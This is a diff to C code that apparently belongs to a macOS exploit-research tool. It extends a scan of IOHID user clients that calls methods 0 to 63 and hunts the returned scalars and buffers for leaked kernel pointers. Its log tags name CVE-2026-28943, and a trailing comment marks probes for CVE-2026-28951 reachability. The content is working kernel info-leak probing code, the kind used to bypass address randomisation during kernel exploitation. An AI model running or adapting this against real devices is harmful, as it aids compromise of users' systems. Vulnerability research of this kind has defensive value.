@@ -1016,7 +1016,7 @@ static void iohid_uc_scan(void)
 {
     const char *classes[] = {"IOHIDEventService", "IOHIDInterface", "IOHIDDevice",
                              "IOHIDEventDriver", "IOHIDResource"};
-    int hits = 0;
+    int hits = 0, opened = 0;
     for (int c = 0; c < 5; c++) {
         io_iterator_t it = 0;
         if (IOServiceGetMatchingServices(kIOMainPortDefault,
@@ -1029,6 +1029,7 @@ static void iohid_uc_scan(void)
                 io_connect_t conn = MACH_PORT_NULL;
                 if (IOServiceOpen(s, mach_task_self(), t, &conn) != KERN_SUCCESS || !conn)
                     continue;
+                opened++;
                 uint8_t in[0x200]; memset(in, 0, sizeof(in));
                 uint8_t out[0x400];
                 for (uint32_t sel = 0; sel < 64; sel++) {
@@ -1057,6 +1058,30 @@ static void iohid_uc_scan(void)
                             }
                         }
                     }
+                    // mixed method: 1 scalar in, struct out (getProperty style)
+                    {
+                        uint64_t ms[8]; uint32_t mc = 8;
+                        size_t mos = sizeof(out);
+                        kr = IOConnectCallMethod(conn, sel, (uint64_t[]){0}, 1,
+                                 in, sizeof(in), ms, &mc, out, &mos);
+                        if (kr == KERN_SUCCESS) {
+                            for (uint32_t i = 0; i < mc; i++) {
+                                if (qword_is_kptr(ms[i])) {
+                                    printf("[i] 28943u HIT-M %s#%d t%u sel%u s%u = 0x%llx\n",
+                                           classes[c], cnt, t, sel, i, ms[i]);
+                                    hits++;
+                                }
+                            }
+                            for (size_t i = 0; i + 8 <= mos; i += 8) {
+                                uint64_t v; memcpy(&v, out + i, 8);
+                                if (qword_is_kptr(v)) {
+                                    printf("[i] 28943u HIT-MS %s#%d t%u sel%u off%zu = 0x%llx\n",
+                                           classes[c], cnt, t, sel, i, v);
+                                    hits++;
+                                }
+                            }
+                        }
+                    }
                 }
                 IOServiceClose(conn);
             }
@@ -1064,7 +1089,7 @@ static void iohid_uc_scan(void)
         }
         IOObjectRelease(it);
     }
-    printf("[i] 28943u: uc scan done hits=%d\n", hits);
+    printf("[i] 28943u: uc scan done hits=%d opened=%d\n", hits, opened);
 }
 
 // ===== CVE-2026-28951 reachability: mount/fs_snapshot probes =====
